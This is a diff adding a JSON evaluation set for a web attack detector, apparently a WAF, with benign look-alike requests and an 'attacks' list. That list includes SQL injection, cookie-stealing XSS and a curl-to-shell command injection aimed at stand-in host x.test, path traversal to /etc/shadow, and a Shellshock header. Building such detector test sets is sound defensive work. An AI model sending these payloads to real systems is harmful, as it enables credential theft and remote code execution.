@@ -1,0 +1,347 @@
+{
+  "_comment": "Requests written separately from the training data and never used to tune it. Used by ml/evaluate_samples.py to report how the detector treats unseen traffic.",
+  "normal": [
+    {
+      "method": "GET",
+      "path": "/rest/products/search",
+      "query": "q=apple juice"
+    },
+    {
+      "method": "GET",
+      "path": "/search",
+      "query": "q=how do I select the right size?"
+    },
+    {
+      "method": "GET",
+      "path": "/search",
+      "query": "q=union square cafes near me"
+    },
+    {
+      "method": "GET",
+      "path": "/search",
+      "query": "q=drop-down menu not working"
+    },
+    {
+      "method": "GET",
+      "path": "/search",
+      "query": "q=1 + 1 = 2"
+    },
+    {
+      "method": "GET",
+      "path": "/search",
+      "query": "q=x > 5 or y < 3"
+    },
+    {
+      "method": "GET",
+      "path": "/products",
+      "query": "min=10&max=200&sort=-price"
+    },
+    {
+      "method": "GET",
+      "path": "/blog/2025/why-i-left-my-job"
+    },
+    {
+      "method": "GET",
+      "path": "/search",
+      "query": "q=echo dot 5th gen"
+    },
+    {
+      "method": "GET",
+      "path": "/search",
+      "query": "q=cat food for kittens"
+    },
+    {
+      "method": "GET",
+      "path": "/search",
+      "query": "q=bash brothers documentary"
+    },
+    {
+      "method": "GET",
+      "path": "/search",
+      "query": "q=the script (band) tickets"
+    },
+    {
+      "method": "GET",
+      "path": "/search",
+      "query": "q=alert(): what does it do in js"
+    },
+    {
+      "method": "GET",
+      "path": "/search",
+      "query": "q=../ meaning in file paths"
+    },
+    {
+      "method": "GET",
+      "path": "/search",
+      "query": "q=SELECT * FROM tutorial for beginners"
+    },
+    {
+      "method": "GET",
+      "path": "/docs",
+      "query": "page=install&os=linux&arch=x86_64"
+    },
+    {
+      "method": "GET",
+      "path": "/api/orders",
+      "query": "status=shipped&since=2026-11-01T00:00:00Z"
+    },
+    {
+      "method": "GET",
+      "path": "/",
+      "query": "utm_source=newsletter&utm_medium=email&utm_campaign=black_friday"
+    },
+    {
+      "method": "GET",
+      "path": "/login",
+      "query": "next=%2Faccount%2Fsettings%3Ftab%3Dprofile"
+    },
+    {
+      "method": "GET",
+      "path": "/products/42",
+      "query": "color=navy%20blue&size=XL"
+    },
+    {
+      "method": "GET",
+      "path": "/search",
+      "query": "q=Smith %26 Wesson history"
+    },
+    {
+      "method": "GET",
+      "path": "/search",
+      "query": "q=50%25 off everything"
+    },
+    {
+      "method": "GET",
+      "path": "/search",
+      "query": "q=café crème brûlée"
+    },
+    {
+      "method": "GET",
+      "path": "/search",
+      "query": "q=%D8%A7%D8%B1%D8%AF%D9%88"
+    },
+    {
+      "method": "POST",
+      "path": "/api/login",
+      "headers": {
+        "content-type": "application/json"
+      },
+      "body": "{\"email\":\"sara.k@example.com\",\"password\":\"P@ss;w0rd!(2026)\"}"
+    },
+    {
+      "method": "POST",
+      "path": "/api/reviews",
+      "headers": {
+        "content-type": "application/json"
+      },
+      "body": "{\"rating\":4,\"text\":\"Good, but the <b>box</b> was damaged... 3/5 for packaging\"}"
+    },
+    {
+      "method": "POST",
+      "path": "/api/cart",
+      "headers": {
+        "content-type": "application/json"
+      },
+      "body": "{\"items\":[{\"id\":12,\"qty\":2},{\"id\":7,\"qty\":1}],\"coupon\":\"SAVE-10\"}"
+    },
+    {
+      "method": "POST",
+      "path": "/contact",
+      "headers": {
+        "content-type": "application/x-www-form-urlencoded"
+      },
+      "body": "name=Ali+Raza&email=ali%40example.com&message=Hi%2C+my+order+%2312345+is+late.+Can+you+check%3F"
+    },
+    {
+      "method": "POST",
+      "path": "/register",
+      "headers": {
+        "content-type": "application/x-www-form-urlencoded"
+      },
+      "body": "username=dev_ops&password=a%26b%7Cc%3Bd&confirm=a%26b%7Cc%3Bd"
+    },
+    {
+      "method": "POST",
+      "path": "/api/notes",
+      "headers": {
+        "content-type": "application/json"
+      },
+      "body": "{\"title\":\"Shell tips\",\"body\":\"use ls -la to list files and cat to print one\"}"
+    },
+    {
+      "method": "POST",
+      "path": "/api/settings",
+      "headers": {
+        "content-type": "application/json"
+      },
+      "body": "{\"theme\":\"dark\",\"notifications\":{\"email\":true,\"sms\":false}}"
+    },
+    {
+      "method": "PUT",
+      "path": "/api/users/9",
+      "headers": {
+        "content-type": "application/json"
+      },
+      "body": "{\"bio\":\"Data person. Likes SQL, Python & long walks.\"}"
+    },
+    {
+      "method": "GET",
+      "path": "/",
+      "headers": {
+        "cookie": "_ga=GA1.2.123456789.1700000000; _gid=GA1.2.987654321.1700000000; cart=3"
+      }
+    },
+    {
+      "method": "GET",
+      "path": "/",
+      "headers": {
+        "cookie": "token=eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiIxMjMifQ.abc; theme=light"
+      }
+    },
+    {
+      "method": "GET",
+      "path": "/",
+      "headers": {
+        "referer": "https://www.google.com/search?q=chokidaar+waf"
+      }
+    },
+    {
+      "method": "GET",
+      "path": "/static/js/vendor.min.js",
+      "query": "v=3.2.1"
+    },
+    {
+      "method": "GET",
+      "path": "/images/banner@2x.png"
+    },
+    {
+      "method": "GET",
+      "path": "/api/search",
+      "query": "q=C%23 vs Java&lang=en"
+    },
+    {
+      "method": "GET",
+      "path": "/search",
+      "query": "q=what is 2^10"
+    },
+    {
+      "method": "GET",
+      "path": "/search",
+      "query": "q=email me at test@example.com"
+    }
+  ],
+  "attacks": [
+    {
+      "method": "GET",
+      "path": "/rest/products/search",
+      "query": "q=')) UNION SELECT id, email, password FROM Users--"
+    },
+    {
+      "method": "GET",
+      "path": "/item",
+      "query": "id=10 AND 1=(SELECT 1 FROM pg_sleep(5))"
+    },
+    {
+      "method": "GET",
+      "path": "/item",
+      "query": "id=-1 OR 3=3"
+    },
+    {
+      "method": "POST",
+      "path": "/rest/user/login",
+      "headers": {
+        "content-type": "application/json"
+      },
+      "body": "{\"email\":\"admin@juice-sh.op'--\",\"password\":\"x\"}"
+    },
+    {
+      "method": "GET",
+      "path": "/search",
+      "query": "q=1'; DELETE FROM orders WHERE '1'='1"
+    },
+    {
+      "method": "GET",
+      "path": "/search",
+      "query": "q=<ScRiPt>fetch('//x.test/'+document.cookie)</sCrIpT>"
+    },
+    {
+      "method": "GET",
+      "path": "/search",
+      "query": "q=<img src=1 onerror=alert(document.domain)>"
+    },
+    {
+      "method": "GET",
+      "path": "/search",
+      "query": "q=<svg/onload=confirm(1)>"
+    },
+    {
+      "method": "POST",
+      "path": "/api/reviews",
+      "headers": {
+        "content-type": "application/json"
+      },
+      "body": "{\"text\":\"<iframe src=\\\"javascript:alert(1)\\\"></iframe>\"}"
+    },
+    {
+      "method": "GET",
+      "path": "/search",
+      "query": "q=%3Cscript%3Ealert(1)%3C%2Fscript%3E"
+    },
+    {
+      "method": "GET",
+      "path": "/download",
+      "query": "file=../../../../etc/shadow"
+    },
+    {
+      "method": "GET",
+      "path": "/download",
+      "query": "file=..%252f..%252f..%252fetc%252fpasswd"
+    },
+    {
+      "method": "GET",
+      "path": "/static/..%2f..%2f..%2fwindows/win.ini"
+    },
+    {
+      "method": "GET",
+      "path": "/view",
+      "query": "page=....//....//....//etc/hosts"
+    },
+    {
+      "method": "GET",
+      "path": "/ping",
+      "query": "host=8.8.8.8;cat /etc/passwd"
+    },
+    {
+      "method": "GET",
+      "path": "/ping",
+      "query": "host=8.8.8.8|id"
+    },
+    {
+      "method": "GET",
+      "path": "/ping",
+      "query": "host=$(curl http://x.test/s.sh|sh)"
+    },
+    {
+      "method": "POST",
+      "path": "/tools/convert",
+      "headers": {
+        "content-type": "application/x-www-form-urlencoded"
+      },
+      "body": "name=a.png%60whoami%60"
+    },
+    {
+      "method": "GET",
+      "path": "/",
+      "headers": {
+        "user-agent": "() { :; }; /bin/bash -c 'id'"
+      }
+    },
+    {
+      "method": "GET",
+      "path": "/",
+      "headers": {
+        "cookie": "session=abc; pref=' OR '1'='1"
+      }
+    }
+  ]
+}
